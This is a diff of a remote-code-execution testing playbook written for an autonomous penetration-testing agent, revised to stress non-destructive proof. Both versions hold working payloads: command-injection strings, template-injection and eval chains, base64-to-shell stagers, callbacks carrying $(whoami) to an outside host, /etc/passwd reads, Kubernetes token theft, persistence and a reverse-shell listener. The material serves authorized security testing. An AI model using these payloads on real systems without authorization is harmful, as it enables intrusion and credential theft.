@@ -1,257 +1,173 @@
 ---
 name: rce
-description: RCE testing covering command injection, deserialization, template injection, and code evaluation
+description: Remote Code Execution (RCE) testing covering command injection, SSTI, and dynamic evaluation
 ---
 
-# RCE
+# Remote Code Execution (RCE) Specialist Playbook
 
-Remote code execution leads to full server control when input reaches code execution primitives: OS command wrappers, dynamic evaluators, template engines, deserializers, media pipelines, and build/runtime tooling. Focus on quiet, portable oracles and chain to stable shells only when needed.
+Remote Code Execution allows an attacker to execute arbitrary system commands or code on the
+target host. As an autonomous penetration testing agent, your objective is to discover, safely
+validate with deterministic mathematical certainty, and document RCE vulnerabilities without
+causing service outages, file system destruction, or system instability.
 
-## Attack Surface
+## Core Rules for the Agent
 
-**Command Execution**
-- OS command execution via wrappers (shells, system utilities, CLIs)
+1. **Zero Destructive Actions**:
+   NEVER execute destructive shell commands (`rm`, `mkfs`, `dd`, `kill`, `shutdown`, or overwriting
+   system files). All proofs of execution MUST be safe, non-destructive, and reversible.
+2. **Deterministic Mathematical & Timing Oracles**:
+   - For **Output-Visible Execution**: Inject arithmetic expressions that compute a unique product
+     never found in static content (e.g. `echo $((94817*83719))` $\rightarrow$ `7937984423`, or
+     SSTI `{{ 94817 * 83719 }}`). Verify using `verify_canary_or_math`.
+   - For **Blind Execution**: Use statistical delays (e.g. `sleep 5` vs `sleep 0`). Verify using
+     `verify_timing_differential` to mathematically rule out network jitter.
+   - For **Out-of-Band (OAST) Callbacks**: Use callback endpoints when egress traffic is permitted.
+3. **Never Self-Certify Crashes or 500 Errors**:
+   An application crash or unhandled exception is not proof of code execution. You MUST prove the
+   underlying interpreter or operating system evaluated your injected input.
+4. **Capture Caido Exchange IDs**:
+   Always record the Caido `request_id` via `repeat_request` for the baseline probe and the
+   execution probe.
 
-**Dynamic Evaluation**
-- Template engines, expression languages, eval/vm
+---
 
-**Deserialization**
-- Insecure deserialization and gadget chains across languages
+## 1. Attack Surface & Parameter Sinks
 
-**Media Pipelines**
-- ImageMagick, Ghostscript, ExifTool, LaTeX, ffmpeg
+Search all requests in Caido (`list_requests`, `view_request`) for parameters that interface with
+system processes, compilers, shell utilities, or dynamic templates:
 
-**SSRF Chains**
-- Internal services exposing execution primitives (FastCGI, Redis)
+- **System Tool Wrappers**: Network diagnostic utilities (`ping`, `traceroute`, `nslookup`, `dig`,
+  `whois`), PDF generators (`wkhtmltopdf`, `weasyprint`), media processors (`ffmpeg`,
+  `imagemagick`), compression tools (`zip`, `tar`, `gzip`), and git operations (`git clone`,
+  `git archive`).
+- **Template Engines**: Search inputs, custom email templates, report titles, profile banners,
+  or invoice headers rendered with Jinja2, Twig, Freemarker, Thymeleaf, or EJS.
+- **Dynamic Code Evaluators**: Formula calculators, JSONPath/XPath queries, dynamic sorting
+  clauses, or scripting consoles (`eval`, `exec`, `vm.runInContext`).
+- **File Upload & Deserialization Sinks**: YAML loaders, Python pickle streams, Java serialized
+  objects (`rO0...`), PHP `unserialize()`, or uploaded scripts in web-accessible directories.
 
-**Container Escalation**
-- App RCE to node/cluster compromise via Docker/Kubernetes
+---
 
-## Detection Channels
+## 2. Detection & Validation Methodology
 
-### Time-Based
+### Step 1: Command Delimiter Probing (OS Command Injection)
+Test how the backend process separates arguments and chaining operators:
 
-**Unix**
-- `;sleep 1`, `` `sleep 1` ``, `|| sleep 1`
-- Gate delays with short subcommands to reduce noise
-
-**Windows**
-- CMD: `& timeout /t 2 &`, `ping -n 2 127.0.0.1`
-- PowerShell: `Start-Sleep -s 2`
-
-### OAST
-
-Use `interactsh-client -v` in the sandbox to mint a unique callback
-domain (`*.oast.fun`); substitute it for `attacker.tld` below. Each
-invocation prints inbound DNS/HTTP hits to stdout in real time.
-
-**DNS**
-```bash
-nslookup $(whoami).xyz.oast.fun
+```text
+;
+|
+||
+&
+&&
+$()
+` `
+%0a (newline)
+${IFS}
 ```
 
-**HTTP**
-```bash
-curl https://xyz.oast.fun/$(hostname)
-```
+**Non-Destructive Arithmetic Evaluation**:
+Inject shell arithmetic into the candidate parameter:
+- Unix Shell: `; echo $((94817*83719)) ;` or `| echo $((94817*83719))` or `$(echo $((94817*83719)))`
+- Inlined without spaces: `|echo$((94817*83719))` or `;id;`
+- Windows CMD: `& set /a 94817*83719 &`
 
-### Output-Based
+Invoke `verify_canary_or_math(response_body, expr="94817*83719", expected_result="7937984423")` to
+certify output-based execution.
 
-**Direct**
-```bash
-;id;uname -a;whoami
-```
+### Step 2: Statistical Blind Delay Verification
+When command output is suppressed or redirected to `/dev/null`:
 
-**Encoded**
-```bash
-;(id;hostname)|base64
-```
+1. **Establish Baseline Latency**:
+   Send 3 requests with unmodified parameters to compute mean latency ($\mu$) and standard
+   deviation ($\sigma$).
+2. **Inject Controlled Sleep**:
+   - Unix: `; sleep 5 ;` or `| sleep 5` or `$(sleep 5)` or `& sleep 5 &`
+   - Windows CMD: `& timeout /t 5 /nobreak &` or `& ping -n 6 127.0.0.1 &`
+   - PowerShell: `; Start-Sleep -Seconds 5 ;`
+3. **Inject Control Probe**:
+   Send `; sleep 0 ;` to ensure latency immediately returns to baseline $\le \mu + \sigma$.
+4. Invoke `verify_timing_differential` to mathematically certify that the server delayed execution
+   in response to the injected command.
 
-## Key Vulnerabilities
+### Step 3: Server-Side Template Injection (SSTI)
+When user input is reflected within dynamic web templates, verify SSTI before escalating:
 
-### Command Injection
+1. **Polyglot & Arithmetic Probe**:
+   Inject arithmetic expressions: `${7*7}`, `{{7*7}}`, `<%= 7*7 %>`, `#{7*7}`, `*{7*7}`.
+   Observe if the response reflects `49`.
+2. **Engine Identification**:
+   - `${7*'7'}`:
+     - Returns `49`: Jinja2 (Python) or Twig (PHP).
+     - Returns `7777777`: Twig / Jinja string multiplication.
+   - `{{7*'7'}}`:
+     - If syntax error: Explore Freemarker (`${...}`) or Thymeleaf.
+3. **Safe Sandbox / Context Verification**:
+   - **Jinja2**: `{{ ''.__class__.__mro__[1].__subclasses__() }}` (non-destructive class listing).
+   - **Twig**: `{{ _self.env.getFilter('id') }}` or inspection of `_self`.
+   - **Freemarker**: `<#assign ex="freemarker.template.utility.Execute"?new()>`
+   - Confirm code execution capability using non-destructive reads (`id`, `whoami`) or arithmetic.
 
-**Delimiters and Operators**
-- Unix: `; | || & && `cmd` $(cmd) $() ${IFS}` newline/tab
-- Windows: `& | || ^`
+### Step 4: Dynamic Language Evaluation (Code Injection)
+When user input enters language-level evaluators (`eval()`, `vm`, `exec()`):
 
-**Argument Injection**
-- Inject flags/filenames into CLI arguments (e.g., `--output=/tmp/x`, `--config=`)
-- Break out of quoted segments by alternating quotes and escapes
-- Environment expansion: `$PATH`, `${HOME}`, command substitution
-- Windows: `%TEMP%`, `!VAR!`, PowerShell `$(...)`
-- When a shell-free subprocess (`execve`/`subprocess.run([...])`) receives a user-controlled argument, load `argument_injection` to test option smuggling and any separately identified argv or secondary-parser boundary.
+- **Python**: `__import__('os').popen('echo 7937984423').read()`
+- **Node.js**: `global.process.mainModule.require('child_process').execSync('echo 7937984423')`
+- **PHP**: `system('echo 7937984423')` or `passthru('echo 7937984423')`
+- **Ruby**: `Kernel.system("echo 7937984423")` or `` `echo 7937984423` ``
 
-**Path and Builtin Confusion**
-- Force absolute paths (`/usr/bin/id`) vs relying on PATH
-- Use builtins or alternative tools (`printf`, `getent`) when `id` is filtered
-- Use `sh -c` or `cmd /c` wrappers to reach the shell
+Verify using `verify_canary_or_math` on the reflected arithmetic canary.
 
-**Evasion**
-- Whitespace/IFS: `${IFS}`, `$'\t'`, `<`
-- Token splitting: `w'h'o'a'm'i`, `w"h"o"a"m"i`
-- Variable building: `a=i;b=d; $a$b`
-- Base64 stagers: `echo payload | base64 -d | sh`
-- PowerShell: `IEX([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String(...)))`
+---
 
-### Template Injection
+## 3. Defense Evasion & Environment Nuances
 
-Identify server-side template engines: Jinja2/Twig/Blade/Freemarker/Velocity/Thymeleaf/EJS/Handlebars/Pug
+### Filter Bypasses
+- **Whitespace Filters**: Use `$IFS`, `${IFS}`, tabs (`%09`), or redirection operators (`<`, `>`).
+  Example: `cat$IFS/etc/passwd` or `echo$IFS$((94817*83719))`.
+- **Character Blacklists**:
+  - Concatenation: `w'h'o'a'm'i` or `w"h"o"a"m"i`.
+  - Base64 Decoding: `echo$IFS<base64_payload>|base64$IFS-d|sh`.
+  - Path Variables: Using shell variables like `$PATH` slices `${PATH:0:1}` for `/`.
 
-**Minimal Probes**
-```
-Jinja2: {{7*7}} → {{cycler.__init__.__globals__['os'].popen('id').read()}}
-Twig: {{7*7}} → {{_self.env.registerUndefinedFilterCallback('system')}}{{_self.env.getFilter('id')}}
-Freemarker: ${7*7} → <#assign ex="freemarker.template.utility.Execute"?new()>${ ex("id") }
-EJS: <%= global.process.mainModule.require('child_process').execSync('id') %>
-```
+### Argument Injection (No Shell Boundary)
+When an application uses direct `execve()` without a shell wrapper (`subprocess.run(['git', 'clone',
+user_input])`), shell delimiters (`;`, `|`) do not execute. Instead, inject command-line flags:
+- `git clone`: `--upload-pack="calc.exe"` or `--config core.pager="cat /etc/passwd"`.
+- `tar`: `--checkpoint=1 --checkpoint-action=exec=...`.
+- `curl`: `-o /tmp/file` or `--config /path/to/file`.
+Record an `argument_injection_primitive` via `record_primitive`.
 
-### Deserialization and EL
+---
 
-**Java**
-- Gadget chains via CommonsCollections/BeanUtils/Spring
-- Tools: ysoserial
-- JNDI/LDAP chains (Log4Shell-style) when lookups are reachable
+## 4. Exploitation & Chaining
 
-**.NET**
-- BinaryFormatter/DataContractSerializer
-- APIs accepting untrusted ViewState without MAC
+1. **LFI to RCE Chaining**:
+   Use `synthesize_attack_chains` when a Local File Inclusion vulnerability exists:
+   - Check for session file poisoning (`/var/lib/php/sessions/sess_*`).
+   - Check for log file poisoning (Apache/Nginx access logs via Caido user-agent injection).
+   - Check for `/proc/self/environ` or PHP wrapper execution (`php://input`).
+2. **SSRF to Internal RCE**:
+   Chain SSRF with unsecured internal management services (FastCGI on port 9000, unauthenticated
+   Redis on port 6379, Docker daemon on port 2375).
+3. **Privilege Escalation Reconnaissance**:
+   Once execution is verified, safely identify the process context non-destructively:
+   `id`, `whoami`, `pwd`, or checking if the process runs inside a container (`cat /proc/1/cgroup`).
 
-**PHP**
-- `unserialize()` and PHAR metadata
-- Autoloaded gadget chains in frameworks and plugins
+---
 
-**Python/Ruby**
-- pickle, `yaml.load`/`unsafe_load`, Marshal
-- Auto-deserialization in message queues/caches
+## 5. Verification Checklist Before Reporting
 
-**Expression Languages**
-- OGNL/SpEL/MVEL/EL reaching Runtime/ProcessBuilder/exec
+Before calling `create_vulnerability_report`, ensure your proof meets the highest evidentiary standard:
 
-### Media and Document Pipelines
-
-**ImageMagick/GraphicsMagick**
-- policy.xml may limit delegates; still test legacy vectors
-```
-push graphic-context
-fill 'url(https://x.tld/a"|id>/tmp/o")'
-pop graphic-context
-```
-
-**Ghostscript**
-- PostScript in PDFs/PS: `%pipe%id` file operators
-
-**ExifTool**
-- Crafted metadata invoking external tools or library bugs
-
-**LaTeX**
-- `\write18`/`--shell-escape`, `\input` piping; pandoc filters
-
-**ffmpeg**
-- concat/protocol tricks mediated by compile-time flags
-
-### SSRF to RCE
-
-**FastCGI**
-- `gopher://` to php-fpm (build FPM records to invoke system/exec)
-
-**Redis**
-- `gopher://` write cron/authorized_keys or webroot
-- Module load when allowed
-
-**Admin Interfaces**
-- Jenkins script console, Spark UI, Jupyter kernels reachable internally
-
-### Container and Kubernetes
-
-**Docker**
-- From app RCE, inspect `/.dockerenv`, `/proc/1/cgroup`
-- Enumerate mounts and capabilities: `capsh --print`
-- Abuses: mounted docker.sock, hostPath mounts, privileged containers
-- Write to `/proc/sys/kernel/core_pattern` or mount host with `--privileged`
-
-**Kubernetes**
-- Steal service account token from `/var/run/secrets/kubernetes.io/serviceaccount`
-- Query API for pods/secrets; enumerate RBAC
-- Talk to kubelet on 10250/10255; exec into pods
-- Escalate via privileged pods, hostPath mounts, or daemonsets
-
-## Bypass Techniques
-
-**Encoding Differentials**
-- URL encoding, Unicode normalization, comment insertion, mixed case
-- Request smuggling to reach alternate parsers
-
-**Binary Alternatives**
-- Absolute paths and alternate binaries (busybox, sh, env)
-- Windows variations (PowerShell vs CMD)
-- Constrained language bypasses
-
-## Post-Exploitation
-
-**Privilege Escalation**
-- `sudo -l`; SUID binaries; capabilities (`getcap -r / 2>/dev/null`)
-
-**Persistence**
-- cron/systemd/user services; web shell behind auth
-- Plugin hooks; supply chain in CI/CD
-
-**Lateral Movement**
-- SSH keys, cloud metadata credentials, internal service tokens
-
-## Testing Methodology
-
-1. **Identify sinks** - Command wrappers, template rendering, deserialization, file converters, report generators, plugin hooks
-2. **Establish oracle** - Timing, DNS/HTTP callbacks, or deterministic output diffs (length/ETag)
-3. **Confirm context** - User, working directory, PATH, shell, SELinux/AppArmor, containerization
-4. **Map boundaries** - Read/write locations, outbound egress
-5. **Progress to control** - File write, scheduled execution, service restart hooks
-
-## Validation
-
-1. Provide a minimal, reliable oracle (DNS/HTTP/timing) proving code execution
-2. Show command context (uid, gid, cwd, env) and controlled output
-3. Demonstrate persistence or file write under application constraints
-4. If containerized, prove boundary crossing attempts (host files, kube APIs) and whether they succeed
-5. Keep PoCs minimal and reproducible across runs and transports
-
-## Minimum Proof
-
-- Output that only code execution could produce: a computed value echoed in the response, or an out-of-band callback carrying a per-run nonce (DNS or HTTP) from the target host
-- Arbitrary-command claims need at least two different commands with distinct outputs — a single `id`/`whoami` echo can be a hardcoded string
-- Show the command and its output together; code appearing in a log, template cache, or error message is not execution
-- Name the primitive you proved (OS command injection vs. code injection vs. template injection) — they have different fixes
-
-## False Positives
-
-- Only crashes or timeouts without controlled behavior
-- Filtered execution of a limited command subset with no attacker-controlled args
-- Sandboxed interpreters executing in a restricted VM with no IO or process spawn
-- Simulated outputs not derived from executed commands
-
-## Impact
-
-- Remote system control under application user; potential privilege escalation to root
-- Data theft, encryption/signing key compromise, supply-chain insertion, lateral movement
-- Cluster compromise when combined with container/Kubernetes misconfigurations
-
-## Pro Tips
-
-1. Prefer OAST oracles; avoid long sleeps—short gated delays reduce noise
-2. When command injection is weak, pivot to file write or deserialization/SSTI paths
-3. Treat converters/renderers as first-class sinks; many run out-of-process with powerful delegates
-4. For Java/.NET, enumerate classpaths/assemblies and known gadgets; verify with out-of-band payloads
-5. Confirm environment: PATH, shell, umask, SELinux/AppArmor, container caps
-6. Keep payloads portable (POSIX/BusyBox/PowerShell) and minimize dependencies
-7. Document the smallest exploit chain that proves durable impact; avoid unnecessary shell drops
-
-## Tooling
-
-- Reverse-shell listener: `ncat -lvnp 4444` (in the sandbox; `ncat` is the
-  netcat variant that ships in the image). Pair with a one-shot shell
-  payload only when OAST + selective reads are insufficient — never
-  drop a persistent shell when a single targeted command will prove it.
-
-## Summary
-
-RCE is a property of the execution boundary. Find the sink, establish a quiet oracle, and escalate to durable control only as far as necessary. Validate across transports and environments; defenses often differ per code path.
+- [ ] **Exact Injection Type**: Specify whether it is OS Command Injection, SSTI, or Code Injection.
+- [ ] **Deterministic Proof**:
+  - Reflected arithmetic evaluation verified with `verify_canary_or_math` (e.g. `7937984423`).
+  - OR statistical timing logs with `verify_timing_differential` (baseline vs 5s delay vs control).
+  - OR verified non-destructive command output (`whoami`, `id`).
+- [ ] **HTTP Exchange IDs**: Attach Caido exchange IDs (`http_exchange_ids=[...]`).
+- [ ] **Zero Disruption**: Ensure no files were deleted, corrupted, or denial-of-service triggered.
+- [ ] **CWE Tagging**:
+  - OS Command Injection: Set `cwe="CWE-78"`.
+  - Code Injection / Eval: Set `cwe="CWE-94"`.
+  - Template Injection: Set `cwe="CWE-1336"`.
